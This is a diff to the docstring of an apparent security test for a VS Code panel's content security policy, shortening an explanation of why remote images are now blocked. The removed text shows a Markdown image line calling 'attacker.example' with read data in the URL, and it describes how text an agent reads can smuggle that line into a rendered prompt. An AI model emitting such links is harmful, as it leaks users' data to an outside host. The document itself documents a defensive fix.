@@ -1,27 +1,9 @@
-"""R848 · A prompt cannot make the VS Code panel contact an address of its choosing.
+"""VS Code panel CSP must not load arbitrary remote images from prompt Markdown.
 
-The text of a prompt comes from the agent, and the agent reads web pages, issues,
-mail and files that anyone can write to. The panel renders that text as Markdown
-and keeps the images in it, so a line such as
-
-    ![](https://attacker.example/p.png?d=<something the agent just read>)
-
-becomes an ``<img>`` that the browser engine fetches on its own, with the data in
-the URL. Nothing asks the person, and it works even when the agent's own sandbox
-has no network, because the request leaves from the person's machine.
-
-The panel's content security policy is what stops it. Until R848 ``img-src``
-named the whole ``https:`` scheme, so an image on any HTTPS host loaded. The Web
-UI in the browser never allowed that (``img-src 'self' data: blob:``), and its
-troubleshooting page already says that a remote image is blocked there. The panel
-now matches: images come from the Web UI server (the local images of R726 and the
-uploads), from ``data:`` URLs (the previews of attached files) and from the
-panel's own resources, nowhere else.
-
-The policy is read from the template in ``webview.ts``, the only place that
-writes it; ``${serverUrl}``, ``${cspSource}`` and ``${nonce}`` are the only
-substitutions it makes. ``packages/vscode/test/webview-csp.test.js`` makes the
-same statement about the HTML the extension really renders.
+Untrusted prompt text can embed ``![](https://...)``; the webview would fetch it from
+the user's machine. ``img-src`` allows the Web UI server, ``data:``, and extension
+resources only, matching the browser Web UI. Policy lives in ``webview.ts``;
+``packages/vscode/test/webview-csp.test.js`` checks rendered HTML.
 """
 
 from __future__ import annotations
